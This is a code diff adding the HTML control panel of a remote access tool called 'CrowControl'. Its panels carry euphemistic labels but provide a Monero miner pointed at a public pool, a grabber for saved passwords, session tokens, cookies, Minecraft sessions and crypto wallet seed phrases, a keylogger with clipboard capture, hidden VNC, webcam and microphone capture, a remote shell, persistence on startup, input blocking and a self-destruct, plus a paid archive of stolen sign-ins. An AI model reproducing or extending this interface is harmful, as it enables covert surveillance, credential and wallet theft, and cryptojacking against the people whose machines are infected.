+            <div class="btn-row">
+              <button class="btn btn-small btn-primary btn-grow" onclick="App.dvMinerStart()">Start</button>
+              <button class="btn btn-small btn-danger btn-grow" onclick="App.dvMinerStop()">Stop</button>
+            </div>
+            <div class="btn-row">
+              <button class="btn btn-small btn-ghost btn-grow" id="dv-miner-remove-btn" onclick="App.dvMinerRemove()" style="border-color:rgba(239,68,68,.4);color:#ef4444">Remove Node</button>
+            </div>
+
+            <details class="mini-details">
+              <summary>Configure pool / wallet</summary>
+              <div class="mini-details-body">
+                <input id="dv-miner-pool" type="text" value="pool.supportxmr.com:3333" placeholder="pool:port" />
+                <input id="dv-miner-wallet" type="text" placeholder="XMR wallet address" />
+              </div>
+            </details>
+          </div>
+        </div>
+
+        <!-- Tool View: Saved Sign-ins -->
+        <div class="tool-view" id="tool-view-grabber" style="display:none; flex-direction:column; height:100%;">
+          <div class="tool-view-hdr">
+            <button class="back-btn" onclick="App.closeToolView()">Back</button>
+            <span class="tool-view-title">Saved Sign-ins &amp; Browsing Data</span>
+          </div>
+          <div class="tool-scroll tool-pad">
+            <button class="btn btn-small btn-primary btn-block" onclick="App.grabTokens()">Refresh Saved Data</button>
+            <div id="grabber-status" class="mini-note center"></div>
+
+            <h4 class="mini-h4">Session Tokens</h4>
+            <div id="grabber-tokens" class="mini-box">No session tokens yet.</div>
+
+            <h4 class="mini-h4">Saved Passwords</h4>
+            <div id="grabber-passwords" class="mini-box mini-box-scroll">No saved passwords yet.</div>
+
+            <h4 class="mini-h4">Browser Cookies</h4>
+            <div id="grabber-cookies" class="mini-box mini-box-scroll">No browsing cookies yet.</div>
+
+            <h4 class="mini-h4">Minecraft Sessions</h4>
+            <div id="grabber-mc" class="mini-box mini-box-scroll">No Minecraft sessions yet.</div>
+
+            <h4 class="mini-h4">Web3 Wallets &amp; Seed Phrases</h4>
+            <div id="grabber-wallets" class="mini-box mini-box-scroll">No wallet profiles yet.</div>
+            <div id="grabber-wallet-files" class="mini-box" style="margin-top:8px;display:none"></div>
+          </div>
+        </div>
+
+        <!-- Tool View: Terminal -->
+        <div class="tool-view" id="tool-view-terminal" style="display:none; flex-direction:column; height:100%;">
+          <div class="tool-view-hdr">
+            <button class="back-btn" onclick="App.closeToolView()">Back</button>
+            <span class="tool-view-title">Terminal</span>
+          </div>
+          <div class="tool-scroll">
+            <div class="tool-section-body open" id="tool-body-terminal">
+              <div class="term-tab-bar">
+                <div class="term-tabs" id="term-tabs"></div>
+                <div class="term-new-wrap">
+                  <button class="term-new-btn" id="term-new-btn" onclick="App.toggleNewSessionMenu(event)">
+                    <span>New</span><span class="vbtn-caret">▾</span>
+                  </button>
+                  <div class="term-new-menu" id="term-new-menu">
+                    <button onclick="App.newSession('cmd')">CMD</button>
+                    <button onclick="App.newSession('powershell')">PowerShell</button>
+                  </div>
+                </div>
+              </div>
+              <div class="term-empty" id="term-empty">
+                <p>No sessions open</p>
+                <div class="btn-row">
+                  <button class="btn btn-small btn-ghost" onclick="App.newSession('cmd')">CMD</button>
+                  <button class="btn btn-small btn-ghost" onclick="App.newSession('powershell')">PowerShell</button>
+                </div>
+              </div>
+              <div class="terminal-output" id="terminal-output" style="display:none;"></div>
+              <div class="terminal-input-row" id="terminal-input-row" style="display:none;">
+                <span class="terminal-prompt" id="terminal-prompt">&gt;</span>
+                <input class="terminal-input" id="terminal-input" type="text" placeholder="Type command…" autocomplete="off" spellcheck="false"/>
+                <button class="terminal-clear-btn" onclick="App.clearTerminal()" title="Clear">Clear</button>
+              </div>
+            </div>
+          </div>
+        </div>
+
+        <!-- Tool View: File Explorer -->
+        <div class="tool-view" id="tool-view-files" style="display:none; flex-direction:column; height:100%;">
+          <div class="tool-view-hdr">
+            <button class="back-btn" onclick="App.closeToolView()">Back</button>
+            <span class="tool-view-title">File Explorer</span>
+          </div>
+          <div class="tool-scroll">
+            <div class="tool-section-body" id="tool-body-files">
+              <div class="files-bar">
+                <button class="vbtn" id="files-up-btn" onclick="App.navUp()" title="Go up">Up</button>
+                <div id="files-breadcrumb" class="files-breadcrumb"></div>
+                <div id="files-spinner" style="display:none; padding:4px;">…</div>
+              </div>
+              <div class="files-shortcuts">
+                <button class="vbtn" onclick="App.fsNavigateTo('%USERPROFILE%\\Desktop')">Desktop</button>
+                <button class="vbtn" onclick="App.fsNavigateTo('%USERPROFILE%\\Downloads')">Downloads</button>
+                <button class="vbtn" onclick="App.fsNavigateTo('%USERPROFILE%\\Documents')">Documents</button>
+                <button class="vbtn" onclick="App.fsNavigateTo('%USERPROFILE%\\Pictures')">Pictures</button>
+                <button class="vbtn" onclick="App.fsNavigateTo('drives')">Drives</button>
+              </div>
+              <div id="files-list" class="files-list">
+                <div class="mini-empty">Loading files...</div>
+              </div>
+              <div class="files-upload">
+                <input type="file" id="upload-input" style="display:none" onclick="this.value=null" onchange="App.handleUploadSelection(event)" multiple />
+                <button class="btn btn-small btn-ghost btn-block" onclick="document.getElementById('upload-input').click()">Upload File</button>
+              </div>
+            </div>
+          </div>
+        </div>
+
+        <!-- Tool View: Keylogger -->
+        <div class="tool-view" id="tool-view-keylogger" style="display:none; flex-direction:column; height:100%;">
+          <div class="tool-view-hdr">
+            <button class="back-btn" onclick="App.closeToolView()">Back</button>
+            <span class="tool-view-title">Input History</span>
+          </div>
+          <div class="kl-toolbar">
+            <button class="btn btn-small btn-primary btn-grow" id="btn-keylogger-start" onclick="App.startKeylogger()" disabled>Start</button>
+            <button class="btn btn-small btn-ghost btn-grow" id="btn-keylogger-stop" onclick="App.stopKeylogger()">Stop</button>
+            <button class="btn btn-small btn-ghost" onclick="App.clearKeylogger()" title="Clear all">Clear</button>
+          </div>
+          <div id="kl-status-bar" class="kl-status-bar">
+            <span id="kl-status-dot" class="mini-dot"></span>
+            <span id="kl-status-text">Running — capturing keystrokes</span>
+            <span class="kl-entry-count" id="kl-entry-count"></span>
+          </div>
+          <div class="kl-tabs">
+            <button id="kl-tab-keys" class="kl-tab" onclick="App.klSwitchTab('keys')">Input</button>
+            <button id="kl-tab-clip" class="kl-tab" onclick="App.klSwitchTab('clipboard')">Clipboard</button>
+            <button id="kl-tab-pass" class="kl-tab" onclick="App.klSwitchTab('passwords')">Saved Sign-ins</button>
+          </div>
+          <div class="kl-search">
+            <input id="kl-search" type="text" placeholder="Search app / window title…" oninput="App.klFilter()" />
+          </div>
+          <div id="kl-panel-keys" class="kl-panel" style="display:flex;"></div>
+          <div id="kl-panel-clipboard" class="kl-panel" style="display:none;"></div>
+          <div id="kl-panel-passwords" class="kl-panel" style="display:none;"></div>
+        </div>
+
+        <!-- Tool View: Processes -->
+        <div class="tool-view" id="tool-view-processes" style="display:none; flex-direction:column; height:100%;">
+          <div class="tool-view-hdr">
+            <button class="back-btn" onclick="App.closeToolView()">Back</button>
+            <span class="tool-view-title">Processes</span>
+          </div>
+          <div class="tool-scroll">
+            <div class="tool-section-body" id="tool-body-processes">
+              <div class="ps-bar">
+                <input id="ps-search" type="text" placeholder="Search processes…" oninput="App.filterProcesses(this.value)" />
+                <button class="vbtn" onclick="App.refreshProcesses()">Refresh</button>
+              </div>
+              <div class="ps-head">
+                <span>Name</span><span>PID</span><span>Mem</span><span>CPU%</span>
+              </div>
+              <div id="ps-list" class="ps-list">
+                <div class="mini-empty">Click Refresh to load</div>
+              </div>
+            </div>
+          </div>
+        </div>
+
+        <!-- Tool View: Camera Preview -->
+        <div class="tool-view" id="tool-view-webcam" style="display:none; flex-direction:column; height:100%;">
+          <div class="tool-view-hdr">
+            <button class="back-btn" onclick="App.closeToolView()">Back</button>
+            <span class="tool-view-title">Camera Preview</span>
+          </div>
+          <div class="tool-scroll">
+            <div class="tool-section-body" id="tool-body-webcam">
+              <div class="tool-btn-bar">
+                <button class="btn btn-small btn-primary btn-grow" id="btn-webcam-start" onclick="App.startWebcam()">Start</button>
+                <button class="btn btn-small btn-ghost btn-grow" id="btn-webcam-stop" onclick="App.stopWebcam()" disabled>Stop</button>
+              </div>
+              <div class="webcam-stage">
+                <div id="webcam-live-badge" class="live-badge" style="display:none;">LIVE</div>
+                <canvas id="webcam-canvas"></canvas>
+                <div id="webcam-placeholder" class="webcam-placeholder">Camera offline</div>
+              </div>
+              <div id="webcam-error" class="mini-error"></div>
+            </div>
+          </div>
+        </div>
+
+        <!-- Tool View: Microphone -->
+        <div class="tool-view" id="tool-view-mic" style="display:none; flex-direction:column; height:100%;">
+          <div class="tool-view-hdr">
+            <button class="back-btn" onclick="App.closeToolView()">Back</button>
+            <span class="tool-view-title">Audio Preview</span>
+          </div>
+          <div class="tool-scroll">
+            <div class="tool-section-body mic-body" id="tool-body-mic">
+              <div class="btn-row mic-actions">
+                <button class="btn btn-small btn-primary btn-grow" id="btn-mic-start" onclick="App.startMic()">Start Listening</button>
+                <button class="btn btn-small btn-ghost btn-grow" id="btn-mic-stop" onclick="App.stopMic()" disabled>Stop</button>
+              </div>
+              <div id="mic-status" class="mini-note">Microphone offline</div>
+              <div id="mic-error" class="mini-error center"></div>
+            </div>
+          </div>
+        </div>
+
+        <!-- Tool View: Live Chat -->
+        <div class="tool-view" id="tool-view-chat" style="display:none; flex-direction:column; height:100%;">
+          <div class="tool-view-hdr">
+            <button class="back-btn" onclick="App.closeToolView()">Back</button>
+            <span class="tool-view-title">Support Chat</span>
+          </div>
+          <div class="tool-scroll">
+            <div class="tool-section-body chat-tool-body" id="tool-body-chat">
+              <div class="tool-btn-bar">
+                <button class="btn btn-small btn-primary btn-grow" id="btn-chat-open" onclick="App.openChat()">Open Chat on Device</button>
+                <button class="btn btn-small btn-ghost btn-grow" id="btn-chat-close" onclick="App.closeChat()" disabled>Close</button>
+              </div>
+              <div id="chat-messages">
+                <div style="text-align:center;color:var(--text-3);padding:20px 0;font-size:11px;">Chat is closed</div>
+              </div>
+              <div class="chat-compose">
+                <input type="text" id="chat-input" placeholder="Type a message..." disabled onkeypress="if(event.key === 'Enter') App.sendChatMessage()" />
+                <button class="btn btn-small btn-primary" id="btn-chat-send" onclick="App.sendChatMessage()" disabled>Send</button>
+              </div>
+            </div>
+          </div>
+        </div>
+
+        <!-- Tool View: Remote Desktop -->
+        <div class="tool-view" id="tool-view-rdp" style="display:none; flex-direction:column; height:100%;">
+          <div class="tool-view-hdr">
+            <button class="back-btn" onclick="App.closeToolView()">Back</button>
+            <span class="tool-view-title">Remote Session</span>
+            <div class="rdp-hdr-actions">
+              <span id="rdp-status" class="rdp-status">Stopped</span>
+              <button class="btn btn-small btn-primary" onclick="App.startRdp()">Start</button>
+              <button class="btn btn-small btn-danger" onclick="App.stopRdp()">Stop</button>
+            </div>
+          </div>
+          <div class="rdp-body">
+            <div class="rdp-stage">
+              <canvas id="rdp-canvas" title="Left-click: Click | Right-click: Right-click | Scroll: Scroll | Drag: Drag"></canvas>
+              <div id="rdp-placeholder" class="rdp-placeholder">
+                <span>Click Start to begin streaming</span>
+              </div>
+            </div>
+            <div class="rdp-controls">
+              <div class="rdp-type-row">
+                <input type="text" id="rdp-type-input" placeholder="Type text to send to device (press Enter)…" onkeydown="if(event.key==='Enter'){App.rdpSendType();event.preventDefault();}" />
+                <button class="btn btn-small btn-ghost" onclick="App.rdpSendType()">Send</button>
+              </div>
+              <div class="rdp-keys">
+                <button class="vbtn" onclick="App.rdpSendKey('enter')">Enter</button>
+                <button class="vbtn" onclick="App.rdpSendKey('backspace')">Backspace</button>
+                <button class="vbtn" onclick="App.rdpSendKey('tab')">Tab</button>
+                <button class="vbtn" onclick="App.rdpSendKey('escape')">Esc</button>
+                <button class="vbtn" onclick="App.rdpSendKey('delete')">Del</button>
+                <button class="vbtn" onclick="App.rdpSendKey('win')">Win</button>
+                <button class="vbtn" onclick="App.rdpSendKey('ctrl+c')">Ctrl+C</button>
+                <button class="vbtn" onclick="App.rdpSendKey('ctrl+v')">Ctrl+V</button>
+                <button class="vbtn" onclick="App.rdpSendKey('ctrl+z')">Ctrl+Z</button>
+                <button class="vbtn" onclick="App.rdpSendKey('ctrl+a')">Ctrl+A</button>
+                <button class="vbtn vbtn-danger" onclick="App.rdpSendKey('ctrl+alt+delete')">Ctrl+Alt+Del</button>
+                <button class="vbtn" onclick="App.rdpSendKey('left')">←</button>
+                <button class="vbtn" onclick="App.rdpSendKey('right')">→</button>
+                <button class="vbtn" onclick="App.rdpSendKey('up')">↑</button>
+                <button class="vbtn" onclick="App.rdpSendKey('down')">↓</button>
+                <button class="vbtn" onclick="App.rdpSendKey('f5')">F5</button>
+                <button class="vbtn" onclick="App.rdpSendKey('printscreen')">PrtSc</button>
+              </div>
+            </div>
+          </div>
+        </div>
+
+        <!-- Tool View: Virtual Desktop -->
+        <div class="tool-view" id="tool-view-hvnc" style="display:none; flex-direction:column; height:100%;">
+          <div class="tool-view-hdr">
+            <button class="back-btn" onclick="App.closeToolView()">Back</button>
+            <span class="tool-view-title">Virtual Desktop</span>
+            <div class="rdp-hdr-actions">
+              <span id="hvnc-status" class="rdp-status">Stopped</span>
+              <button class="btn btn-small btn-primary" id="hvnc-start-btn" onclick="App.startHvnc()">Start</button>
+              <button class="btn btn-small btn-danger" id="hvnc-stop-btn" onclick="App.stopHvnc()" disabled>Stop</button>
+            </div>
+          </div>
+          <div class="rdp-body hvnc-body">
+            <div class="rdp-stage hvnc-stage">
+              <canvas id="hvnc-canvas" title="Left-click: Click | Right-click: Right-click | Scroll: Scroll | Drag: Drag"></canvas>
+              <div id="hvnc-placeholder" class="rdp-placeholder">
+                <span>Start Virtual Desktop to open an isolated session</span>
+              </div>
+              <div id="hvnc-live-badge" class="hvnc-badge" style="display:none;"><i></i>VIRTUAL DESKTOP</div>
+            </div>
+            <div class="rdp-controls hvnc-controls">
+              <div class="hvnc-launch-row">
+                <button class="vbtn" onclick="App.hvncLaunch('explorer.exe')">Explorer</button>
+                <button class="vbtn" onclick="App.hvncLaunch('cmd.exe')">CMD</button>
+                <button class="vbtn" onclick="App.hvncLaunch('notepad.exe')">Notepad</button>
+                <button class="vbtn" onclick="App.hvncLaunch('mspaint.exe')">Paint</button>
+              </div>
+              <div class="rdp-type-row">
+                <input type="text" id="hvnc-type-input" placeholder="Type text on hidden desktop..." onkeydown="if(event.key==='Enter'){App.hvncSendType();event.preventDefault();}" />
+                <button class="btn btn-small btn-ghost" onclick="App.hvncSendType()">Send</button>
+              </div>
+              <div class="rdp-keys">
+                <button class="vbtn" onclick="App.hvncSendKey('enter')">Enter</button>
+                <button class="vbtn" onclick="App.hvncSendKey('backspace')">Backspace</button>
+                <button class="vbtn" onclick="App.hvncSendKey('tab')">Tab</button>
+                <button class="vbtn" onclick="App.hvncSendKey('escape')">Esc</button>
+                <button class="vbtn" onclick="App.hvncSendKey('delete')">Del</button>
+                <button class="vbtn" onclick="App.hvncSendKey('ctrl+c')">Ctrl+C</button>
+                <button class="vbtn" onclick="App.hvncSendKey('ctrl+v')">Ctrl+V</button>
+                <button class="vbtn" onclick="App.hvncSendKey('ctrl+a')">Ctrl+A</button>
+                <button class="vbtn" onclick="App.hvncSendKey('left')">Left</button>
+                <button class="vbtn" onclick="App.hvncSendKey('right')">Right</button>
+                <button class="vbtn" onclick="App.hvncSendKey('up')">Up</button>
+                <button class="vbtn" onclick="App.hvncSendKey('down')">Down</button>
+                <button class="vbtn" onclick="App.hvncSendKey('f5')">F5</button>
+                <button class="vbtn" onclick="App.hvncSendKey('printscreen')">PrtSc</button>
+              </div>
+              <div class="hvnc-custom-row">
+                <input type="text" id="hvnc-program-input" placeholder="Launch custom app on hidden desktop..." onkeydown="if(event.key==='Enter'){App.hvncLaunchCustom();event.preventDefault();}" />
+                <button class="btn btn-small btn-ghost" onclick="App.hvncLaunchCustom()">Run</button>
+              </div>
+              <div class="hvnc-note">Runs apps on an isolated desktop. Your local mouse, keyboard and visible desktop stay untouched.</div>
+            </div>
+          </div>
+        </div>
+
+        <!-- Tool View: Audio Player -->
+        <div class="tool-view" id="tool-view-audio" style="display:none; flex-direction:column; height:100%;">
+          <div class="tool-view-hdr">
+            <button class="back-btn" onclick="App.closeToolView()">Back</button>
+            <span class="tool-view-title">Audio Playback</span>
+          </div>
+          <div class="tool-scroll">
+            <div class="tool-section-body tool-pad" id="tool-body-audio">
+              <p class="mini-copy">Play an audio file on the device.</p>
+              <div class="btn-row">
+                <input type="text" id="audio-path" placeholder="C:\path\to\audio.mp3" class="input-grow" />
+                <button class="btn btn-small btn-ghost" onclick="document.getElementById('audio-upload-input').click()">Upload</button>
+                <input type="file" id="audio-upload-input" accept="audio/*" style="display:none;" onchange="App.uploadAndPlayAudio(this)" />
+              </div>
+              <div class="btn-row">
+                <button class="btn btn-small btn-primary btn-grow" onclick="App.playAudio()">Play</button>
+                <button class="btn btn-small btn-danger btn-grow" onclick="App.stopAudio()">Stop</button>
+              </div>
+            </div>
+          </div>
+        </div>
+
+        <!-- Tool View: Notification Banner -->
+        <div class="tool-view" id="tool-view-msgbox" style="display:none; flex-direction:column; height:100%;">
+          <div class="tool-view-hdr">
+            <button class="back-btn" onclick="App.closeToolView()">Back</button>
+            <span class="tool-view-title">Notification Banner</span>
+          </div>
+          <div class="tool-scroll">
+            <div class="tool-section-body tool-pad" id="tool-body-msgbox">
+              <p class="mini-copy">Show a custom message on the device.</p>
+              <label class="mini-field-lbl" for="msgbox-title">Title</label>
+              <input type="text" id="msgbox-title" placeholder="Message" value="CrowControl" />
+              <label class="mini-field-lbl" for="msgbox-text">Message Content</label>
+              <textarea id="msgbox-text" placeholder="Type your message here..."></textarea>
+              <label class="mini-field-lbl" for="msgbox-style">Icon Style</label>
+              <select id="msgbox-style">
+                <option value="0">None</option>
+                <option value="64">Information (i)</option>
+                <option value="48">Warning (!)</option>
+                <option value="16">Error (x)</option>
+              </select>
+              <button class="btn btn-small btn-primary btn-block" onclick="App.showMsgBox()">Show Notification Banner</button>
+            </div>
+          </div>
+        </div>
+
+        <!-- Tool View: Fullscreen Alert -->
+        <div class="tool-view" id="tool-view-jumpscare" style="display:none; flex-direction:column; height:100%;">
+          <div class="tool-view-hdr">
+            <button class="back-btn" onclick="App.closeToolView()">Back</button>
+            <span class="tool-view-title">Fullscreen Alert</span>
+            <span class="js-hdr-tag">FULLSCREEN</span>
+          </div>
+          <div class="tool-scroll tool-pad js-pad">
+            <div class="js-preview" id="js-preview">
+              <img class="js-preview-img" src="jumpscare.png" alt="Alert image preview" draggable="false" />
+              <div class="js-preview-scan" aria-hidden="true"></div>
+              <span class="js-preview-badge"><i></i>LIVE PREVIEW</span>
+              <span class="js-preview-corner">SIGNAL 01</span>
+              <div class="js-preview-flash" aria-hidden="true"></div>
+            </div>
+
+            <p class="mini-copy">Shows a fullscreen alert with the image above and optional sound, then closes automatically.</p>
+
+            <div class="js-field">
+              <div class="js-field-head">
+                <span class="mini-label">Duration</span>
+                <span class="js-duration-val" id="js-duration-val">4s</span>
+              </div>
+              <input type="range" id="js-duration" class="js-range" min="2" max="10" step="1" value="4" oninput="App.jumpscareDurationChange(this.value)" />
+              <div class="js-range-marks"><span>2s</span><span>6s</span><span>10s</span></div>
+            </div>
+
+            <label class="js-toggle" for="js-sound">
+              <input type="checkbox" id="js-sound" checked />
+              <span class="js-toggle-text">
+                <strong>Alert sound</strong>
+                <span>Plays a generated sound while the alert is shown</span>
+              </span>
+            </label>
+
+            <button class="btn btn-small btn-block js-trigger-btn" id="js-trigger-btn" onclick="App.triggerJumpscare()">
+              <span class="js-trigger-dot"></span>Send Alert
+            </button>
+
+            <div id="jumpscare-status" class="mini-box js-status">Ready &mdash; the device will show it fullscreen. It stays locked on screen until the timer ends.</div>
+          </div>
+        </div>
+
+        <!-- Tool View: Display Tools -->
+        <div class="tool-view" id="tool-view-troll" style="display:none; flex-direction:column; height:100%;">
+          <div class="tool-view-hdr">
+            <button class="back-btn" onclick="App.closeToolView()">Back</button>
+            <span class="tool-view-title">Display Tools</span>
+            <span class="js-hdr-tag">FX</span>
+          </div>
+          <div class="tool-scroll tool-pad">
+            <p class="mini-copy">Screen effects, audio controls and input blocking on the device. Everything can be reset from here.</p>
+
+            <div class="mini-label">Screen FX</div>
+            <div class="btn-row" style="flex-wrap:wrap;gap:6px">
+              <button class="btn btn-small btn-ghost" onclick="App.screenFxRotate(90)">Rotate 90&deg;</button>
+              <button class="btn btn-small btn-ghost" onclick="App.screenFxRotate(180)">Rotate 180&deg;</button>
+              <button class="btn btn-small btn-ghost" onclick="App.screenFxRotate(270)">Rotate 270&deg;</button>
+              <button class="btn btn-small btn-primary" onclick="App.screenFxRotate(0)">Reset Rotation</button>
+            </div>
+            <div class="btn-row" style="flex-wrap:wrap;gap:6px;margin-top:6px">
+              <button class="btn btn-small btn-ghost" onclick="App.screenFxInvert(true)">Invert Colors</button>
+              <button class="btn btn-small btn-ghost" onclick="App.screenFxInvert(false)">Normal Colors</button>
+              <button class="btn btn-small btn-ghost" onclick="App.monitorPower(false)">Monitor Off</button>
+              <button class="btn btn-small btn-ghost" onclick="App.monitorPower(true)">Monitor On</button>
+            </div>
+
+            <div class="mini-label" style="margin-top:14px">Volume Takeover</div>
+            <div class="btn-row" style="align-items:center;gap:8px">
+              <input type="range" id="troll-volume" min="0" max="100" value="100" style="flex:1" oninput="document.getElementById('troll-volume-val').textContent=this.value+'%'" />
+              <span id="troll-volume-val" class="mini-note" style="width:40px">100%</span>
+              <button class="btn btn-small btn-primary" onclick="App.volumeSet(parseInt(document.getElementById('troll-volume').value,10))">Set</button>
+            </div>
+            <div class="btn-row" style="flex-wrap:wrap;gap:6px;margin-top:6px">
+              <button class="btn btn-small btn-ghost" onclick="App.volumeSet(0)">0%</button>
+              <button class="btn btn-small btn-ghost" onclick="App.volumeSet(25)">25%</button>
+              <button class="btn btn-small btn-ghost" onclick="App.volumeSet(50)">50%</button>
+              <button class="btn btn-small btn-ghost" onclick="App.volumeSet(100)">100%</button>
+              <button class="btn btn-small btn-danger" onclick="App.volumeMute(true)">Mute</button>
+              <button class="btn btn-small btn-ghost" onclick="App.volumeMute(false)">Unmute</button>
+            </div>
+            <div class="btn-row" style="flex-wrap:wrap;gap:6px;margin-top:6px">
+              <button class="btn btn-small btn-primary" onclick="App.volumeChaos(10)">Volume Chaos (10s)</button>
+              <button class="btn btn-small btn-ghost" onclick="App.volumeChaos(5)">Chaos (5s)</button>
+              <button class="btn btn-small btn-ghost" onclick="App.volumeChaosStop()">Stop &amp; Restore</button>
+            </div>
+
+            <div class="mini-label" style="margin-top:14px">Text to Speech</div>
+            <textarea id="troll-tts-text" placeholder="Type what the device should say out loud..." style="width:100%;min-height:62px;resize:vertical"></textarea>
+            <div class="btn-row" style="align-items:center;gap:8px;margin-top:6px;flex-wrap:wrap">
+              <span class="mini-note">Rate</span>
+              <input type="range" id="troll-tts-rate" min="-10" max="10" step="1" value="0" style="flex:1;min-width:70px" oninput="document.getElementById('troll-tts-rate-val').textContent=this.value" />
+              <span id="troll-tts-rate-val" class="mini-note" style="width:24px">0</span>
+              <span class="mini-note">Vol</span>
+              <input type="range" id="troll-tts-vol" min="0" max="100" step="1" value="100" style="flex:1;min-width:70px" oninput="document.getElementById('troll-tts-vol-val').textContent=this.value+'%'" />
+              <span id="troll-tts-vol-val" class="mini-note" style="width:40px">100%</span>
+            </div>
+            <div class="btn-row" style="flex-wrap:wrap;gap:6px;margin-top:6px">
+              <button class="btn btn-small btn-primary" onclick="App.ttsSpeak()">Speak</button>
+              <button class="btn btn-small btn-ghost" onclick="App.ttsPreset('I see you.')">"I see you."</button>
+              <button class="btn btn-small btn-ghost" onclick="App.ttsPreset('Never gonna give you up, never gonna let you down.')">Rickroll line</button>
+              <button class="btn btn-small btn-ghost" onclick="App.ttsPreset('Your PC has been compromised.')">"Compromised"</button>
+            </div>
+
+            <div class="mini-label" style="margin-top:14px">Block Mouse &amp; Keyboard</div>
+            <div class="btn-row" style="gap:8px;align-items:center">
+              <input type="number" id="troll-block-secs" value="15" min="1" max="300" style="width:74px" />
+              <span class="mini-note">seconds</span>
+              <button class="btn btn-small btn-danger" onclick="App.blockInput(parseInt(document.getElementById('troll-block-secs').value,10)||15)">Block Input</button>
+              <button class="btn btn-small btn-ghost" onclick="App.unblockInput()">Unblock Now</button>
+            </div>
+            <div class="mini-note" style="margin-top:4px">The device's mouse and keyboard are paused until the timer ends or you click Unblock Now.</div>
+
+            <div id="troll-status" class="mini-box" style="margin-top:14px">Ready.</div>
+          </div>
+        </div>
+
+        <!-- Tool View: App Focus -->
+        <div class="tool-view" id="tool-view-blocker" style="display:none; flex-direction:column; height:100%;">
+          <div class="tool-view-hdr">
+            <button class="back-btn" onclick="App.closeToolView()">Back</button>
+            <span class="tool-view-title">App Focus</span>
+          </div>
+          <div class="tool-scroll tool-pad">
+            <div id="blocker-status" class="mini-box">Loading current state…</div>
+            <div class="mini-label">Common Apps</div>
+            <div id="blocker-grid" class="blocker-grid"></div>
+            <div class="mini-label">Custom App</div>
+            <div class="btn-row">
+              <input id="blocker-custom-input" type="text" placeholder="e.g. steam.exe" class="input-grow" />
+              <button class="btn btn-small btn-danger" onclick="App.blockerToggleCustom()">Block</button>
+              <button class="btn btn-small btn-ghost" onclick="App.blockerUnblockCustom()">Unblock</button>
+            </div>
+            <button class="btn btn-small btn-ghost btn-block" onclick="App.blockerClearAll()">Unblock Everything</button>
+          </div>
+        </div>
+
+        <!-- Tool View: Open Link -->
+        <div class="tool-view" id="tool-view-openurl" style="display:none; flex-direction:column; height:100%;">
+          <div class="tool-view-hdr">
+            <button class="back-btn" onclick="App.closeToolView()">Back</button>
+            <span class="tool-view-title">Open Link</span>
+          </div>
+          <div class="tool-scroll tool-pad">
+            <div class="btn-row">
+              <input id="openurl-input" type="text" placeholder="https://example.com" class="input-grow" onkeydown="if(event.key==='Enter')App.openUrl()" />
+              <button class="btn btn-small btn-primary" onclick="App.openUrl()">Open</button>
+            </div>
+            <div id="openurl-feedback" class="mini-box" style="display:none;"></div>
+            <div class="mini-label">Quick Launch</div>
+            <div id="openurl-presets" class="url-presets"></div>
+          </div>
+        </div>
+
+        <!-- Tool View: Set Wallpaper -->
+        <div class="tool-view" id="tool-view-wallpaper" style="display:none; flex-direction:column; height:100%;">
+          <div class="tool-view-hdr">
+            <button class="back-btn" onclick="App.closeToolView()">Back</button>
+            <span class="tool-view-title">Set Wallpaper</span>
+          </div>
+          <div class="tool-scroll tool-pad">
+            <p class="mini-copy">Click below to choose an image from your computer and apply it as the device's desktop wallpaper.</p>
+            <button class="upload-drop" onclick="App.triggerWallpaperUpload()">
+              <span class="upload-drop-title">Click to Choose Image from PC</span>
+              <span class="upload-drop-sub">Opens your Explorer (PNG, JPG, BMP, WEBP). Sets immediately.</span>
+            </button>
+            <div id="wallpaper-status" class="mini-box">Ready — select any image to apply.</div>
+          </div>
+        </div>
+
+        <!-- Tool View: System Info -->
+        <div class="tool-view" id="tool-view-sysinfo" style="display:none; flex-direction:column; height:100%;">
+          <div class="tool-view-hdr">
+            <button class="back-btn" onclick="App.closeToolView()">Back</button>
+            <span class="tool-view-title">System Info</span>
+            <button class="vbtn hdr-right-btn" onclick="App.refreshSysInfo()">Refresh</button>
+          </div>
+          <div class="tool-scroll">
+            <div class="tool-section-body" id="tool-body-sysinfo">
+              <div id="sysinfo-content" class="sysinfo-content">
+                <div class="mini-empty">Loading…</div>
+              </div>
+            </div>
+          </div>
+        </div>
+
+        <!-- Tool View: Device Actions -->
+        <div class="tool-view" id="tool-view-power" style="display:none; flex-direction:column; height:100%;">
+          <div class="tool-view-hdr">
+            <button class="back-btn" onclick="App.closeToolView()">Back</button>
+            <span class="tool-view-title">Device Actions</span>
+          </div>
+          <div class="tool-scroll">
+            <div class="tool-section-body" id="tool-body-power">
+              <div class="power-section-inner">
+                <div class="power-row">
+                  <div class="power-row-info">
+                    <span class="power-row-title">Run on startup</span>
+                    <span class="power-row-sub">Keep the connector active after reboot</span>
+                  </div>
+                  <button class="toggle-switch" id="btn-startup" onclick="App.toggleStartup()">
+                    <span class="toggle-track"><span class="toggle-thumb"></span></span>
+                    <span id="btn-startup-label">OFF</span>
+                  </button>
+                </div>
+                <button class="power-btn power-btn-warning" onclick="App.sendRestart()">Restart Device</button>
+                <button class="power-btn power-btn-danger" onclick="App.sendShutdown()">Shut Down Device</button>
+                <button class="power-btn power-btn-danger power-btn-destruct" onclick="App.sendSelfDestruct()">Remove Device (Delete Connector)</button>
+              </div>
+            </div>
+          </div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- ── Confirm Modal ──────────────────────────────────────────────────────── -->
+  <!-- Offline Access Modal (Pro) -->
+  <div id="cc-offline-modal" class="modal-overlay" role="dialog" aria-modal="true" aria-labelledby="offline-modal-title">
+    <div class="modal-card offline-modal-card">
+      <div class="offline-modal-head">
+        <div class="offline-head-main">
+          <div class="modal-kicker">Offline Access <span class="offline-sep">/</span> Pro Archive</div>
+          <div class="offline-title-row">
+            <h3 id="offline-modal-title" class="modal-title">Device</h3>
+            <span id="offline-modal-status" class="offline-pill">OFFLINE</span>
+            <span class="plan-tag pro">PRO</span>
+          </div>
+          <div id="offline-modal-meta" class="offline-head-meta">Loading saved device data...</div>
+        </div>
+        <button class="modal-x" type="button" onclick="App.closeOfflineBrowser()" aria-label="Close">&times;</button>
+      </div>
+      <div class="offline-tabs" role="tablist" aria-label="Offline browser sections">
+        <button id="offline-tab-stats" class="offline-tab active" type="button" role="tab" aria-selected="true" onclick="App.offlineSwitchTab('stats')">PC Stats <span id="offline-stats-count" class="offline-count">0</span></button>
+        <button id="offline-tab-creds" class="offline-tab" type="button" role="tab" aria-selected="false" onclick="App.offlineSwitchTab('creds')">Saved Sign-ins <span id="offline-creds-count" class="offline-count">0</span></button>
+      </div>
+      <div id="offline-modal-body" class="offline-modal-body">
